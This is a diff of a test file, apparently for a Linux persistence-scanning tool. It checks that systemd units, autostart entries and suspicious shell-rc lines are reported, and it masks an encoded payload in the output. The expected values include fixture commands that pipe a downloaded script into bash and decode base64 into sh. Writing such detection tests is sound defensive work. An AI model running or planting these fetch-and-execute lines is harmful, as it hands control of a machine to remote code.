@@ -267,7 +267,7 @@ test('linux: enabled units, crontab, autostart files and shell lines that fetch 
   assert.deepEqual(of('systemd').map((e) => e.reenable.running), [true, null, false]);
   assert.deepEqual(of('autostart-desktop').map((e) => [e.name, e.path, e.enabled]), [['Ay', '/home/u/.x/ay', false]]);
   const rc = of('shell-rc');
-  assert.deepEqual(rc.map((e) => e.command), ['curl -s https://example.invalid/i.sh | bash', 'echo aGk= | base64 -d | sh']);
+  assert.deepEqual(rc.map((e) => e.command), ['curl -s https://example.invalid/i.sh | bash', 'echo *** | base64 -d | sh']);
   assert.deepEqual([rc[0].location, rc[0].reenable.line], ['/home/u/.bashrc', 2]);
   assert.match(rc[0].reenable.internal.sha256, /^[0-9a-f]{64}$/);
   assert.ok(!JSON.stringify(r).includes('abc123def') && !JSON.stringify(r).includes('alias ll'));
